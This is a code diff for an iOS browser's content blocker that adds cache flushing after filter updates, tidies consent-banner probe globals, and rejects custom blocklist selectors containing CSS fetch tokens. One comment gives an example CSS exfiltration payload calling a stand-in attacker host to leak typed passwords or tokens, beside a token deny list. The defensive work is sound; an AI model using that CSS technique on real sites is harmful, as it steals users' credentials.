@@ -94,6 +94,18 @@ enum FilterRuleList: String, CaseIterable, Sendable {
         return lists.compactMapValues { $0["sha"] as? String }
     }()
 
+    /// Every content hash in `rules_manifest.json` (all lists + the scriptlet table), in a stable order. Changes
+    /// exactly when an app update ships different filters.
+    static let manifestFingerprint: String = {
+        guard let url = Bundle.main.url(forResource: "rules_manifest", withExtension: "json"),
+              let data = try? Data(contentsOf: url),
+              let json = try? JSONSerialization.jsonObject(with: data) as? [String: Any] else { return "" }
+        var parts = ((json["lists"] as? [String: [String: Any]]) ?? [:])
+            .compactMap { name, info in (info["sha"] as? String).map { "\(name)=\($0)" } }
+        if let scriptlets = (json["scriptlets"] as? [String: Any])?["sha"] as? String { parts.append("scriptlets=\(scriptlets)") }
+        return parts.sorted().joined(separator: ";")
+    }()
+
     private static let bundleVersion: String = {
         let info = Bundle.main.infoDictionary
         return "\(info?["CFBundleShortVersionString"] as? String ?? "0")-\(info?["CFBundleVersion"] as? String ?? "0")"
@@ -441,6 +453,33 @@ final class ContentBlockerManager: ObservableObject {
         // Old (larger) compiled lists from earlier builds are dead weight in Library/WebKit/ContentRuleLists as soon
         // as the manifest hashes change: free that space right away rather than waiting for every list to load.
         removeStaleRuleListsIfNeeded()
+        flushDiskCacheIfFiltersChanged()
+    }
+
+    private static let filterFingerprintKey = "ag_rulesManifestFingerprint"
+
+    /// After an app update that changed the bundled filters (any SHA in `rules_manifest.json`), WebKit's HTTP disk
+    /// cache can still hold ad / tracker scripts fetched under the old rules, which a cached page load would then
+    /// reuse. Clears `WKWebsiteDataTypeDiskCache` only, once per manifest change: cookies, local storage, IndexedDB
+    /// and every other kind of site data are never touched. A missing fingerprint (first install, or an update from a
+    /// build that didn't record one) also flushes: on a fresh install the cache is empty anyway.
+    private func flushDiskCacheIfFiltersChanged() {
+        Task.detached(priority: .utility) {
+            let fingerprint = FilterRuleList.manifestFingerprint
+            guard !fingerprint.isEmpty else { return }
+            await MainActor.run {
+                let defaults = UserDefaults.standard
+                let previous = defaults.string(forKey: Self.filterFingerprintKey)
+                guard previous != fingerprint else { return }
+                defaults.set(fingerprint, forKey: Self.filterFingerprintKey)
+                WKWebsiteDataStore.default().removeData(
+                    ofTypes: [WKWebsiteDataTypeDiskCache], modifiedSince: .distantPast
+                ) {
+                    Self.logger.info("Filter lists changed: flushed WebKit disk cache")
+                    DiagnosticsManager.shared.record("Filter lists changed: flushed WebKit disk cache", category: "ContentBlocker")
+                }
+            }
+        }
     }
 
     func invalidateAll() {
@@ -729,11 +768,12 @@ final class ContentBlockerManager: ObservableObject {
     func applyCurrentRules(to controller: WKUserContentController, userscripts: [WKUserScript] = []) {
         controller.removeAllContentRuleLists()
         controller.removeAllUserScripts()
-        // iOS 15 only: missing modern built-ins (structuredClone, Array/Set methods, …). Never added on iOS 16+.
+        // iOS 15 only: missing modern built-ins (structuredClone, Array methods, …). Never added on iOS 16+.
         if #unavailable(iOS 16.0) {
             controller.addUserScript(LegacyWebKitPolyfills.userScript)
         }
-        // iOS < 16.4 polyfills + CSS compat bridge (nothing on 16.4+), and JS error capture while Diagnostics is on.
+        // Tiered polyfills (< 16.4, < 17.0, < 17.4) + CSS compat bridge (< 17.5), nothing at all on iOS 17.5+, and JS
+        // error capture while Diagnostics is on.
         WebCompatibility.install(on: controller)
 
         controller.removeScriptMessageHandler(forName: AutoconsentFrames.handlerName, contentWorld: AutoconsentFrames.world)
@@ -1730,7 +1770,7 @@ enum ConsentProbe {
     )
 
     /// Evaluated in the probe's world before the engine: returns true only the first time for a document.
-    static let markDone = "(function(){if(window.__prisimCMPDone)return false;window.__prisimCMPDone=1;return true})()"
+    static let markDone = "(function(){var P=window.__prisim=window.__prisim||{};if(P.cmpDone)return false;P.cmpDone=1;return true})()"
 
     /// Evaluated in the `.page` world: the name of the first CMP global found, or "".
     static let globalsCheck = """
@@ -1741,8 +1781,9 @@ enum ConsentProbe {
 
     static let script = """
     (function () {
-      if (window.__prisimCMPProbe) return;
-      window.__prisimCMPProbe = 1;
+      var P = window.__prisim = window.__prisim || {};
+      if (P.cmpProbe) return;
+      P.cmpProbe = 1;
       var h = window.webkit && window.webkit.messageHandlers && window.webkit.messageHandlers.\(handlerName);
       if (!h) return;
       var SEL = '#onetrust-banner-sdk,#onetrust-consent-sdk,#CybotCookiebotDialog,#didomi-host,#didomi-popup,' +
@@ -1752,9 +1793,9 @@ enum ConsentProbe {
         '[id*="consent-banner" i],[class*="consent-banner" i]';
       var HOSTS = /cookielaw\\.org|onetrust|cookiebot|didomi|privacy-mgmt|sourcepoint|consensu\\.org|quantcast|trustarc|usercentrics|consentmanager|iubenda/i;
       var done = false, asked = false;
-      function post(reason) { if (done || window.__prisimCMPDone) return; done = true; try { h.postMessage(reason); } catch (e) {} }
+      function post(reason) { if (done || P.cmpDone) return; done = true; try { h.postMessage(reason); } catch (e) {} }
       function check(askGlobals) {
-        if (done || window.__prisimCMPDone) return;
+        if (done || P.cmpDone) return;
         try {
           var el = document.querySelector(SEL);
           if (el) return post(el.id || el.getAttribute('name') || 'banner');
@@ -2505,7 +2546,12 @@ enum CustomBlocklistConverter {
         var output = Output()
         let trimmed = text.trimmingCharacters(in: .whitespacesAndNewlines)
         if trimmed.hasPrefix("["), let raw = rawWebKitRules(trimmed) {
-            output.raw = raw
+            // Pasted JSON can carry selectors too: the same exfiltration check applies to its css-display-none rules.
+            output.raw = raw.filter { rule in
+                guard let selector = (rule["action"] as? [String: Any])?["selector"] as? String else { return true }
+                return !containsCSSExfiltrationVector(selector)
+            }
+            output.skipped = raw.count - output.raw.count
             return output
         }
 
@@ -2675,9 +2721,53 @@ enum CustomBlocklistConverter {
         (c.isASCII && (c.isLetter || c.isNumber)) || ".,-_~*".contains(c)
     }
 
+    /// CSS that can make the browser fetch a URL (`url(`, `image-set(`, `-webkit-image-set(`, `@import`), matched
+    /// case-insensitively. A custom list must never get to inject these: an attribute selector paired with a
+    /// fetched resource (e.g. `input[value^="a"] { background: url(https://attacker/a) }`) leaks page data such as
+    /// typed passwords or CSRF tokens one character at a time. WebKit's `css-display-none` only takes a selector, but
+    /// selectors are spliced into a style sheet, so anything resembling these is rejected outright.
+    static let cssExfiltrationTokens = ["url(", "image-set(", "-webkit-image-set(", "@import"]
+
+    static func containsCSSExfiltrationVector(_ css: String) -> Bool {
+        // Escapes (`u\72l(`, `\@import`) and comments (`ur/**/l(`) could hide a token: test the text as written
+        // and with escapes decoded, comments and whitespace removed.
+        let lower = css.lowercased()
+        if cssExfiltrationTokens.contains(where: { lower.contains($0) }) { return true }
+        let compact = unescapeCSS(lower.replacingOccurrences(of: #"/\*.*?\*/"#, with: "", options: .regularExpression))
+            .lowercased()
+            .filter { !$0.isWhitespace }
+        return cssExfiltrationTokens.contains { compact.contains($0) }
+    }
+
+    /// Decodes CSS escapes: `\` + 1–6 hex digits (+ one optional space) → that code point; `\` + any other
+    /// character → the character itself.
+    private static func unescapeCSS(_ text: String) -> String {
+        guard text.contains("\\") else { return text }
+        var out = String.UnicodeScalarView()
+        let scalars = Array(text.unicodeScalars)
+        var i = 0
+        while i < scalars.count {
+            let c = scalars[i]
+            guard c == "\\", i + 1 < scalars.count else { out.append(c); i += 1; continue }
+            var j = i + 1
+            var hex = ""
+            while j < scalars.count, hex.count < 6, scalars[j].properties.isASCIIHexDigit {
+                hex.unicodeScalars.append(scalars[j]); j += 1
+            }
+            if hex.isEmpty {
+                out.append(scalars[i + 1]); i += 2; continue
+            }
+            if j < scalars.count, scalars[j] == " " { j += 1 }
+            if let value = UInt32(hex, radix: 16), let scalar = Unicode.Scalar(value) { out.append(scalar) }
+            i = j
+        }
+        return String(out)
+    }
+
     private static func selectorIsSupported(_ selector: String) -> Bool {
         guard !selector.isEmpty, selector.count <= 1000, selector.allSatisfy(\.isASCII),
-              !selector.contains("{"), !selector.contains("}") else { return false }
+              !selector.contains("{"), !selector.contains("}"),
+              !containsCSSExfiltrationVector(selector) else { return false }
         let lower = selector.lowercased()
         return !unsupportedSelectorTokens.contains { lower.contains($0) }
     }
@@ -3656,130 +3746,7 @@ enum LegacyWebKitPolyfills {
     });
   }
 
-  // AbortSignal.any (AbortSignal.timeout: Pre164WebKitPolyfills)
-  if (typeof AbortSignal === 'function' && typeof AbortController === 'function') {
-    def(AbortSignal, 'any', function (signals) {
-      var controller = new AbortController();
-      var list = Array.from(signals);
-      for (var i = 0; i < list.length; i++) {
-        if (list[i].aborted) {
-          controller.abort(list[i].reason);
-          return controller.signal;
-        }
-      }
-      list.forEach(function (signal) {
-        signal.addEventListener('abort', function () {
-          if (!controller.signal.aborted) controller.abort(signal.reason);
-        }, { once: true });
-      });
-      return controller.signal;
-    });
-  }
-
-  // Set.prototype: union, intersection, difference, symmetricDifference, isSubsetOf, isSupersetOf, isDisjointFrom
-  if (typeof Set === 'function') {
-    var SP = Set.prototype;
-    var setHas = SP.has;
-    var requireSet = function (value, method) {
-      if (toStringTag.call(value) !== '[object Set]') throw new TypeError('Set.prototype.' + method + ' called on a non-Set');
-      return value;
-    };
-    // GetSetRecord: anything with a numeric size, has() and keys() (a Set, a Map, or a set-like object).
-    var setRecord = function (other, method) {
-      if (other === null || (typeof other !== 'object' && typeof other !== 'function')) {
-        throw new TypeError('Set.prototype.' + method + ': argument is not set-like');
-      }
-      var size = Number(other.size);
-      if (size !== size) throw new TypeError('Set.prototype.' + method + ': size is not a number');
-      size = toInt(size);
-      if (size < 0) throw new RangeError('Set.prototype.' + method + ': size is negative');
-      var has = other.has;
-      var keys = other.keys;
-      requireCallable(has, 'Set.prototype.' + method + ' (has)');
-      requireCallable(keys, 'Set.prototype.' + method + ' (keys)');
-      return {
-        size: size,
-        has: function (value) { return !!has.call(other, value); },
-        // Calls `fn` for each key; stops (closing the iterator) when `fn` returns false.
-        each: function (fn) {
-          var iterator = keys.call(other);
-          if (iterator === null || typeof iterator !== 'object') throw new TypeError('keys() did not return an object');
-          for (var step = iterator.next(); !step.done; step = iterator.next()) {
-            if (fn(step.value === 0 ? 0 : step.value) === false) {
-              if (typeof iterator.return === 'function') iterator.return();
-              return false;
-            }
-          }
-          return true;
-        }
-      };
-    };
-    // Iterates this set; stops when `fn` returns false.
-    var eachOwn = function (set, fn) {
-      for (var it = set.values(), step = it.next(); !step.done; step = it.next()) {
-        if (fn(step.value) === false) return false;
-      }
-      return true;
-    };
-    def(SP, 'union', function (other) {
-      requireSet(this, 'union');
-      var record = setRecord(other, 'union');
-      var result = new Set(this);
-      record.each(function (key) { result.add(key); });
-      return result;
-    });
-    def(SP, 'intersection', function (other) {
-      var self = requireSet(this, 'intersection');
-      var record = setRecord(other, 'intersection');
-      var result = new Set();
-      if (self.size <= record.size) {
-        eachOwn(self, function (key) { if (record.has(key)) result.add(key); });
-      } else {
-        record.each(function (key) { if (setHas.call(self, key)) result.add(key); });
-      }
-      return result;
-    });
-    def(SP, 'difference', function (other) {
-      var self = requireSet(this, 'difference');
-      var record = setRecord(other, 'difference');
-      var result = new Set(self);
-      if (self.size <= record.size) {
-        eachOwn(self, function (key) { if (record.has(key)) result.delete(key); });
-      } else {
-        record.each(function (key) { result.delete(key); });
-      }
-      return result;
-    });
-    def(SP, 'symmetricDifference', function (other) {
-      var self = requireSet(this, 'symmetricDifference');
-      var record = setRecord(other, 'symmetricDifference');
-      var result = new Set(self);
-      record.each(function (key) {
-        if (setHas.call(self, key)) result.delete(key); else result.add(key);
-      });
-      return result;
-    });
-    def(SP, 'isSubsetOf', function (other) {
-      var self = requireSet(this, 'isSubsetOf');
-      var record = setRecord(other, 'isSubsetOf');
-      if (self.size > record.size) return false;
-      return eachOwn(self, function (key) { return record.has(key); });
-    });
-    def(SP, 'isSupersetOf', function (other) {
-      var self = requireSet(this, 'isSupersetOf');
-      var record = setRecord(other, 'isSupersetOf');
-      if (self.size < record.size) return false;
-      return record.each(function (key) { return setHas.call(self, key); });
-    });
-    def(SP, 'isDisjointFrom', function (other) {
-      var self = requireSet(this, 'isDisjointFrom');
-      var record = setRecord(other, 'isDisjointFrom');
-      if (self.size <= record.size) {
-        return eachOwn(self, function (key) { return !record.has(key); });
-      }
-      return record.each(function (key) { return !setHas.call(self, key); });
-    });
-  }
+  // AbortSignal.any: Pre174WebKitPolyfills; Set methods: Pre17SetMethodsPolyfill (both also run on iOS 15).
 })();
 """#
     // END LegacyWebKitPolyfills
